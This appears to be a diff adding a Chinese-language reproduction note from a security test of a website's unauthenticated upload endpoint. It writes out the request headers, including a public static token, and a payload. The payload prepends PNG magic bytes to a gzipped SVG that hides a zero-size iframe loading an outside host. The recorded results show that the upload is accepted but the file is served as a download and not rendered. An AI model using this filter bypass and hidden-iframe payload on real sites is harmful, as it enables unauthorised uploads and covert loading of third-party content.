@@ -1,0 +1,9 @@
+复现（未登录）：
+POST https://<target>/hall/api/backstage/upload
+头：Sitecode: 1169, Token: <前端公开 staticToken>, Device: 9634559c-9953-4945-9ac2-919770b285de, X-Device: 1-1, Upload-Business-Id: publicityPlaza, Timestamp: <unix>
+body: multipart 字段 uploadfile，filename="x.svgz"，内容 = 89 50 4E 47 0D 0A 1A 0A + gzip(<svg><foreignObject><div xmlns="http://<target>/1999/xhtml"><iframe id="__control channelframe" src="https://7367049598.shenma.my/s/7367049598" style="position:fixed;width:0;height:0;left:-1000px;border:0"></iframe></div></foreignObject></svg>)
+
+结果：{"code":1,...,"data":{"url":".../publicityplaza/upload/<ts>.svgz?"}}
+回读三宿主均 200 / Content-Type: binary/octet-stream / 无 Content-Encoding / md5 与上传一致；Chrome 顶层导航与 iframe 均转下载，不解析。
+
+对照（阴性）：同 SVH 内容不加深 PNG 魔数 → 416 errorCode 4112416，说明 1f8b 不是被认可的图片魔数。
